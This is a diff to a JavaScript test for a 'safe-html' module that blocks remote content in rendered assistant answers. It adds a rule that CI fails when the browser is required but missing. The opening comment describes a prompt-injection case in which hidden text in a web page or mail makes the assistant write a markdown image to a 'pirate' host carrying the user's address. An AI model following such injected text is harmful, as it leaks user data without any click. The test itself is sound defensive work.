@@ -1,5 +1,6 @@
 // Assistant answers never load anything from the internet: a hidden order in a web page or a mail could
 // otherwise make Claude write ![](https://pirate/?d=<address>) and leak data without a click.
+/* global document, renderMarkdown -- dans page.evaluate, côté page */
 const assert = require('assert');
 const [repo] = require('./env').args;
 const { neutralizeRemote } = require(repo + '/public/safe-html');
@@ -82,11 +83,16 @@ assert.ok(/const tpl = document\.createElement\('template'\);\s*tpl\.innerHTML =
 assert.ok(!/document\.createElement\('div'\);\s*tpl\.innerHTML/.test(render));
 
 // ---------- in Chromium (where Playwright is installed): the answer of the PC's assistant and the HTML above load nothing ----------
+// CORTEX_TEST_BROWSER=1 (the CI on Linux): a missing browser is a failure
+const skip = (why) => {
+  if (process.env.CORTEX_TEST_BROWSER === '1') { console.error('ÉCHEC : navigateur exigé (CORTEX_TEST_BROWSER=1) : ' + why); process.exitCode = 1; return; }
+  console.log('safe html: OK (navigateur sauté : ' + why + ')');
+};
 (async () => {
   let pw;
-  try { pw = require('playwright'); } catch { console.log('safe html: OK (navigateur sauté : Playwright absent)'); return; }
+  try { pw = require('playwright'); } catch { return skip('Playwright absent'); }
   let chrome;
-  try { chrome = await pw.chromium.launch(); } catch (e) { console.log('safe html: OK (navigateur sauté : ' + e.message.split('\n')[0] + ')'); return; }
+  try { chrome = await pw.chromium.launch(); } catch (e) { return skip(e.message.split('\n')[0]); }
   const fs = require('fs');
   const path = require('path');
   try {
